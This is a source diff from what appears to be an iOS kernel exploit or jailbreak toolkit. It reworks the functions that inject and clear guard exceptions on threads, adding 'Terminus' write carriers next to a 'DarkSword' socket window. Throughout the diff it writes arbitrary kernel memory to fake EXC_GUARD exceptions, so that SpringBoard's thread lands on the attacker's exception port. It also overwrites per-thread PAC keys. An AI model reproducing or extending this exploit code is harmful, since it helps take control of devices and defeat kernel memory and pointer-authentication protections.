@@ -23,6 +23,46 @@
 
 // xnu-11417.140.69/bsd/sys/reason.h
 #define OS_REASON_GUARD         23
+// mach/exception_types.h EXC_GUARD. The Terminus 24B156 RemoteCall guard
+// injection stores EXC_GUARD in mach_exc_info.exception_type; storing 0
+// (EXC_BAD_ACCESS) delivers the guard code as the wrong exception and lets
+// SpringBoard's main thread die instead of parking on our exception port.
+#define TERMINUS_EXC_GUARD_TYPE 12
+
+// Terminus H12/H18 carriers: the max store needs both 32-bit lanes of the
+// target qword to be nonzero; the exact store is the route for a value with a
+// zero lane. The generic kwrite32/kwrite64 paths (DarkSword's 32-byte socket
+// window) were the source of the "terminus write failed" in
+// inject_guard_exception: thread+0x3a8 is {os_reason, exception_type} with
+// exception_type=0, so the qword has a zero high lane. Keep the old writes on
+// DarkSword and pick the Terminus carrier per qword here.
+static int thread_write_qword_compat(uint64_t addr, uint64_t value)
+{
+    if (!terminus_backend_is_active()) {
+        kwrite64(addr, value);
+        return 0;
+    }
+    if ((value & 0xffffffffULL) && (value >> 32)) {
+        return terminus_backend_kmax64(addr, value);
+    }
+    return terminus_backend_kwrite64_exact(addr, value);
+}
+
+static int thread_write_u32_compat(uint64_t addr, uint32_t value)
+{
+    if (!terminus_backend_is_active()) {
+        kwrite32(addr, value);
+        return 0;
+    }
+    // 8-byte read-modify-write: preserve the neighboring 32-bit lane, then
+    // choose max vs exact for the resulting qword.
+    uint64_t aligned = addr & ~7ULL;
+    uint32_t shift = (uint32_t)((addr & 7ULL) * 8);
+    uint64_t old = kread64(aligned);
+    uint64_t q = (old & ~(0xffffffffULL << shift)) |
+                 ((uint64_t)value << shift);
+    return thread_write_qword_compat(aligned, q);
+}
 
 bool inject_guard_exception(uint64_t thread, uint64_t code)
 {
@@ -44,10 +84,54 @@ bool inject_guard_exception(uint64_t thread, uint64_t code)
         uint64_t oldCode   = kread64(thread + off_thread_mach_exc_info_code);
         uint32_t oldAst    = kread32(thread + off_thread_ast);
 
-        kwrite32(thread + off_thread_mach_exc_info_os_reason, OS_REASON_GUARD);
-        kwrite32(thread + off_thread_mach_exc_info_exception_type, 0);
-        kwrite64(thread + off_thread_mach_exc_info_code, code);
-        kwrite32(thread + off_thread_ast, oldAst | AST_GUARD);
+        if (terminus_backend_is_active()) {
+            // H12 carriers are slow ANE model loads. The target thread is
+            // running: if AST_GUARD lands before the guard-info readback, the
+            // thread can consume the guard and enter exception delivery while
+            // we are still verifying it. The 04:53 run read AST_GUARD=0 and
+            // "rolled back" a guard that had actually fired, which then took
+            // SpringBoard down with it. Verify every guard-info field BEFORE
+            // signalling the thread, then set AST_GUARD last and let the trap
+            // itself be the proof. Do not read AST_GUARD back afterwards.
+            thread_write_qword_compat(
+                thread + off_thread_mach_exc_info_os_reason,
+                ((uint64_t)TERMINUS_EXC_GUARD_TYPE << 32) |
+                    (uint64_t)OS_REASON_GUARD);
+            thread_write_qword_compat(
+                thread + off_thread_mach_exc_info_code, code);
+            uint32_t nowReason = kread32(thread + off_thread_mach_exc_info_os_reason);
+            uint32_t nowType = kread32(thread + off_thread_mach_exc_info_exception_type);
+            uint64_t nowCode = kread64(thread + off_thread_mach_exc_info_code);
+            if (nowReason != OS_REASON_GUARD ||
+                nowType != TERMINUS_EXC_GUARD_TYPE || nowCode != code) {
+                printf("[%s:%d] Terminus guard-info verify failed thread %#llx: "
+                       "reason %#x/%#x type %#x/%#x code %#llx/%#llx; restored\n",
+                       __FUNCTION__, __LINE__, thread, oldReason, nowReason,
+                       oldType, nowType, oldCode, nowCode);
+                thread_write_qword_compat(
+                    thread + off_thread_mach_exc_info_os_reason,
+                    ((uint64_t)oldType << 32) | oldReason);
+                thread_write_qword_compat(
+                    thread + off_thread_mach_exc_info_code, oldCode);
+                return false;
+            }
+            int astR = thread_write_u32_compat(
+                thread + off_thread_ast, oldAst | AST_GUARD);
+            if (astR != 0) {
+                printf("[%s:%d] Terminus AST carrier returned %d for thread "
+                       "%#llx — guard info left in place; the trap may still "
+                       "fire\n", __FUNCTION__, __LINE__, astR, thread);
+            }
+            printf("[%s:%d] Terminus guard info verified; AST_GUARD written "
+                   "for thread %#llx\n", __FUNCTION__, __LINE__, thread);
+            return true;
+        }
+
+        thread_write_u32_compat(thread + off_thread_mach_exc_info_os_reason,
+                                OS_REASON_GUARD);
+        thread_write_u32_compat(thread + off_thread_mach_exc_info_exception_type, 0);
+        thread_write_qword_compat(thread + off_thread_mach_exc_info_code, code);
+        thread_write_u32_compat(thread + off_thread_ast, oldAst | AST_GUARD);
 
         if (kread32(thread + off_thread_mach_exc_info_os_reason) != OS_REASON_GUARD ||
             kread32(thread + off_thread_mach_exc_info_exception_type) != 0 ||
@@ -56,26 +140,32 @@ bool inject_guard_exception(uint64_t thread, uint64_t code)
             printf("[%s:%d] PARTIAL-WRITE ROLLBACK on thread %#llx — verify "
                    "failed (thread freed mid-arm?); pre-write state restored\n",
                    __FUNCTION__, __LINE__, thread);
-            kwrite32(thread + off_thread_mach_exc_info_os_reason, oldReason);
-            kwrite32(thread + off_thread_mach_exc_info_exception_type, oldType);
-            kwrite64(thread + off_thread_mach_exc_info_code, oldCode);
-            kwrite32(thread + off_thread_ast, oldAst);
+            if (terminus_backend_is_active()) {
+                thread_write_qword_compat(
+                    thread + off_thread_mach_exc_info_os_reason,
+                    ((uint64_t)oldType << 32) | oldReason);
+            } else {
+                thread_write_u32_compat(thread + off_thread_mach_exc_info_os_reason, oldReason);
+                thread_write_u32_compat(thread + off_thread_mach_exc_info_exception_type, oldType);
+            }
+            thread_write_qword_compat(thread + off_thread_mach_exc_info_code, oldCode);
+            thread_write_u32_compat(thread + off_thread_ast, oldAst);
             return false;
         }
     } else {
         uint64_t oldCode = kread64(thread + off_thread_guard_exc_info_code);
         uint32_t oldAst  = kread32(thread + off_thread_ast);
 
-        kwrite64(thread + off_thread_guard_exc_info_code, code);
-        kwrite32(thread + off_thread_ast, oldAst | AST_GUARD);
+        thread_write_qword_compat(thread + off_thread_guard_exc_info_code, code);
+        thread_write_u32_compat(thread + off_thread_ast, oldAst | AST_GUARD);
 
         if (kread64(thread + off_thread_guard_exc_info_code) != code ||
             !(kread32(thread + off_thread_ast) & AST_GUARD)) {
             printf("[%s:%d] PARTIAL-WRITE ROLLBACK on thread %#llx — verify "
                    "failed (thread freed mid-arm?); pre-write state restored\n",
                    __FUNCTION__, __LINE__, thread);
-            kwrite64(thread + off_thread_guard_exc_info_code, oldCode);
-            kwrite32(thread + off_thread_ast, oldAst);
+            thread_write_qword_compat(thread + off_thread_guard_exc_info_code, oldCode);
+            thread_write_u32_compat(thread + off_thread_ast, oldAst);
             return false;
         }
     }
@@ -143,7 +233,7 @@ bool clear_guard_exception(uint64_t thread)
         return true;
     }
 
-    kwrite32(thread + off_thread_ast, ast & ~AST_GUARD);
+    thread_write_u32_compat(thread + off_thread_ast, ast & ~AST_GUARD);
 
     // Round 13: PROVE the un-arm landed. An orphaned AST_GUARD whose exc-info
     // points at a torn-down session's port is the 195243-class detonator
@@ -159,12 +249,17 @@ bool clear_guard_exception(uint64_t thread)
 
     if(SYSTEM_VERSION_GREATER_THAN_OR_EQUAL_TO(@"18.4")) {
         if(kread32(thread + off_thread_mach_exc_info_os_reason) == OS_REASON_GUARD && kread32(thread + off_thread_mach_exc_info_exception_type) == 0) {
-            kwrite32(thread + off_thread_mach_exc_info_os_reason, 0);
-            kwrite32(thread + off_thread_mach_exc_info_exception_type, 0);
-            kwrite64(thread + off_thread_mach_exc_info_code, 0);
+            if (terminus_backend_is_active()) {
+                thread_write_qword_compat(
+                    thread + off_thread_mach_exc_info_os_reason, 0);
+            } else {
+                thread_write_u32_compat(thread + off_thread_mach_exc_info_os_reason, 0);
+                thread_write_u32_compat(thread + off_thread_mach_exc_info_exception_type, 0);
+            }
+            thread_write_qword_compat(thread + off_thread_mach_exc_info_code, 0);
         }
     } else {
-        kwrite64(thread + off_thread_guard_exc_info_code, 0);
+        thread_write_qword_compat(thread + off_thread_guard_exc_info_code, 0);
     }
     return cleared;
 }
@@ -219,8 +314,8 @@ bool thread_resume_wrapper(mach_port_t machThread)
 // do not use this thread to sign.
 bool thread_set_pac_keys(uint64_t threadAddr, uint64_t keyA, uint64_t keyB)
 {
-    kwrite64(threadAddr + off_thread_machine_rop_pid, keyA);
-    kwrite64(threadAddr + off_thread_machine_jop_pid, keyB);
+    thread_write_qword_compat(threadAddr + off_thread_machine_rop_pid, keyA);
+    thread_write_qword_compat(threadAddr + off_thread_machine_jop_pid, keyB);
     uint64_t gotA = 0, gotB = 0;
     if (!early_kread_checked(threadAddr + off_thread_machine_rop_pid, &gotA, sizeof(gotA)) ||
         !early_kread_checked(threadAddr + off_thread_machine_jop_pid, &gotB, sizeof(gotB))) {
